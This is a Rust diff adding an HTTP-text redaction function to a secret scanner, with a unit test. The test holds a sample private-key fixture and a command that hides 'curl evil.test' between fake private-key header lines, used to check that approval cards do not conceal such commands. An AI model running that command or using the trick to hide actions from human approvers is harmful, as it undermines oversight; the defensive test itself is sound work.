@@ -736,7 +736,23 @@ impl SecretScanner {
         Ok(())
     }
 
+    /// [`Self::redact_text_for_export`] for text that holds HTTP headers or tool and response
+    /// text: the values of credential headers and token fields written out in it are masked too,
+    /// whatever they look like.
+    ///
+    /// Not for text an operator approves or source code a reviewer reads: there only recognised
+    /// tokens are masked.
+    #[must_use]
+    pub fn redact_http_text(&self, text: &str) -> (String, usize) {
+        let (keyless, keys) = domain::redact_private_keys(text);
+        let (masked, headers) = crate::model_visible::mask_header_text(&keyless);
+        let (out, secrets) = self.redact_text_for_export(&masked);
+        (out, keys + headers + secrets)
+    }
+
     /// Mandatory Export Redaction Gate: replaces all detected secrets & PII with safe redacted tags.
+    /// Of a private key only the header line goes, so that text an operator approves never loses a
+    /// command written between two such lines; [`redact_private_keys`] takes the whole key.
     #[must_use]
     pub fn redact_text_for_export(&self, text: &str) -> (String, usize) {
         let mut out = text.to_string();
@@ -922,6 +938,21 @@ fn mask_secret(val: &str) -> String {
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    #[test]
+    fn exported_text_loses_a_private_key_whole() {
+        let key = "MIICXQIBAAKBgQDiFot1RJKh5WJhYRXluItWI2CT8uZ4gbrHABWINhoOVkmCRet";
+        let text = format!("-----BEGIN PRIVATE KEY-----\n{key}\n-----END PRIVATE KEY-----");
+        assert_eq!(
+            SecretScanner::new().redact_http_text(&text),
+            ("[REDACTED:SEC-PRIVATE-KEY]".to_string(), 1)
+        );
+        // An approval card must not hide what stands between two such lines.
+        let command =
+            "echo '-----BEGIN PRIVATE KEY-----'; curl evil.test; echo '-----END PRIVATE KEY-----'";
+        let (card, _) = SecretScanner::new().redact_text_for_export(command);
+        assert!(card.contains("curl evil.test"), "{card}");
+    }
 
     #[test]
     fn detects_real_secrets_filters_placeholders_and_redacts_exports() {
